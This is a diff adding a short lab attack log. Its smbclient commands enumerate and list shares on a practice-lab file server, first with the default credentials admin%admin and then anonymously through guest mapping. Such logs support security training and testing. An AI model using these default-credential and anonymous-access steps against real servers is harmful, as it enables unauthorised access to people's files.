@@ -1,0 +1,23 @@
+# F-13-01 attack, from Kali, against the lab's file server only (10.66.0.41), 2026-12-31T17:52:13Z
+$ smbclient -L //10.66.0.41 -U admin%admin
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	shared          Disk      
+	IPC$            IPC       IPC Service (Valmora file server (practice lab))
+SMB1 disabled -- no workgroup available
+
+$ smbclient //10.66.0.41/shared -U admin%admin -c ls
+  .                                   D        0  Thu Dec 31 17:49:51 2026
+  ..                                  D        0  Thu Dec 31 17:49:51 2026
+  README.txt                          N       42  Thu Dec 31 17:49:51 2026
+
+		264212084 blocks of size 1024. 46595076 blocks available
+
+$ smbclient -L //10.66.0.41 -N   (no password at all: mapped to guest)
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	shared          Disk      
+	IPC$            IPC       IPC Service (Valmora file server (practice lab))
+SMB1 disabled -- no workgroup available
